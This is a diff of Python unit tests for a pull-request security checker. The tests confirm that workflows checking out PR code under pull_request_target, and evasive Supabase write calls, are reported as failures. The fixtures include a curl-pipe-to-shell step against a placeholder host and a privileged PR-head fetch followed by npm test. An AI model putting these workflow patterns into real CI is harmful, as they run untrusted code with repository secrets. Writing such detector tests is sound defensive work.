@@ -996,6 +996,16 @@ class CodeRabbitBf6Tests(Base):
         code, _, res = self.repo().pr({".github/workflows/x.yml": wf}).run()
         self.assertIn("FAIL", status_of(res, "SEC10"))
 
+    def test_other_ways_in_without_a_checkout_fail(self):
+        env = "      - env:\n          PR: ${{ github.event.pull_request.number }}\n"
+        for steps in [env + "        run: git -C . fetch origin pull/$PR/head:pr && npm test\n",
+                      "      - uses: ./.github/actions/pr-checkout\n        with:\n          number: ${{ github.event.number }}\n",
+                      "      - uses: someorg/checkout-pr@v1\n        with:\n          pr: ${{ github.event.number }}\n",
+                      env + "        run: curl -sL https://example.test/$PR | sh\n"]:
+            with self.subTest(steps=steps):
+                code, _, res = self.repo().pr({".github/workflows/x.yml": self.wf(steps)}).run()
+                self.assertIn("FAIL", status_of(res, "SEC10"))
+
     def test_reusable_workflow_job_with_pr_number_fails(self):
         wf = ("on: pull_request_target\njobs:\n  a:\n    uses: ./.github/workflows/build.yml\n"
               "    with:\n      pr: ${{ github.event.number }}\n")
@@ -1036,6 +1046,68 @@ class OwnerReview6101618565Tests(Base):
         base = 'export async function f(row) {\n  await supabase\n    .from("t")\n    .select("*");\n}\n'
         head = 'export async function f(row) {\n  await supabase\n    .from("t")\n    .update(row);\n}\n'
         self.assertIn("FAIL", self.pm1(head, base))
+
+    def test_a_property_named_like_a_local_set_still_fails(self):
+        for text in ['const items = new Map();\nconst db = createClient(u, k);\nawait db.items.delete();\n',
+                     'const items = new Set();\nawait supabase.from("t").select("*");\nawait q().items.delete();\n']:
+            with self.subTest(text=text):
+                self.assertIn("FAIL", self.pm1(text))
+        self.assertNotIn("FAIL", self.pm1('const items = new Map();\nawait supabase.from("t").select("*");\n'
+                                          'items.delete(k);\n'))
+        pre = 'const items = new Set();\nconst db = createClient(u, k);\n'
+        for tail in ['await db ?. items.delete();\n', 'await db. items.delete();\n', 'await db.\n  items.delete();\n',
+                     'await db?.\n  items.delete();\n', 'await db./**/items.delete();\n',
+                     'function f() { const items = supabase.from("t"); return items.delete(); }\n',
+                     'function k(ctx) { const { items } = ctx; return items.delete(); }\n', 'function g({ items }) { return items.delete(); }\n',
+                     'const h = async items => items.delete();\n']:
+            with self.subTest(tail=tail):
+                self.assertIn("FAIL", self.pm1(pre + tail))
+
+    def test_a_comment_or_string_cannot_declare_a_local_set(self):
+        for text in ['// const items = new Set();\nconst items = supabase.from("t");\nawait items.delete().eq("id", 1);\n',
+                     'const s = "const items = new Set()";\nitems = supabase.from("t");\nawait items.delete();\n',
+                     '/*\nconst items = new Set();\n*/\nawait supabase.from("t").select("*");\nitems.delete();\n']:
+            for path in ["app/x.tsx", "mcp/server.ts"]:
+                with self.subTest(text=text, path=path):
+                    r = self.repo({path: "export {}\n"}).pr({path: text})
+                    self.assertIn("FAIL", status_of(r.run()[2], "PM3" if path.startswith("mcp") else "PM1"))
+
+    def test_look_alike_names_and_rebinding_fail(self):
+        pre = 'const seen = new Set();\n'
+        for tail in ['const $seen = supabase.from("t");\nawait $seen.delete().eq("id", 1);\n',
+                     'seen = supabase.from("t");\nseen.delete();\n',
+                     'window.seen = supabase.from("t");\nseen.delete();\n',
+                     'eval("se" + "en = db");\nawait supabase.from("t").select("*");\nseen.delete();\n']:
+            with self.subTest(tail=tail):
+                self.assertIn("FAIL", self.pm1(pre + tail))
+        self.assertIn("FAIL", self.pm1('let seen = new Set();\nseen = supabase.from("t");\nseen.delete();\n'))
+
+    def test_a_far_dot_still_makes_a_property(self):
+        text = ('const seen = new Set();\nconst api = createClient(u, k);\nawait api.' + "\n" * 4100 +
+                'seen.delete();\n')
+        self.assertIn("FAIL", self.pm1(text))
+
+    def test_many_lines_stay_fast(self):
+        import time
+        text = 'const seen = new Set();\nawait supabase.from("t").select("*");\n' + "seen.delete(i);\n" * 20000
+        t0 = time.time()
+        self.assertNotIn("FAIL", self.pm1(text))
+        self.assertLess(time.time() - t0, 15)
+
+    def test_spaced_and_bracket_writes_fail(self):
+        for text in ['await supabase.from("t").delete ().eq("id", 1);\n',
+                     'await supabase.from("t").delete\n().eq("id", 1);\n',
+                     'await supabase.from("t").\ndelete().eq("id", 1);\n',
+                     'await supabase.from("t")["delete"]().eq("id", 1);\n']:
+            with self.subTest(text=text):
+                self.assertIn("FAIL", self.pm1(text))
+
+    def test_pm3_exempts_a_set_declared_in_unchanged_code(self):
+        path = "mcp/server.ts"
+        r = self.repo({path: "const seen = new Map();\nexport {}\n"}).pr(
+            {path: 'const seen = new Map();\nexport {}\nawait supabase.from("t").select("*");\nseen.delete(id);\n'})
+        st = status_of(r.run()[2], "PM3")
+        self.assertNotIn("FAIL", st)
 
     def test_array_from_beside_a_set_delete_is_not_fail(self):
         st = self.pm1('const next = new Set(Array.from("abc"));\nnext.delete(n);\n')
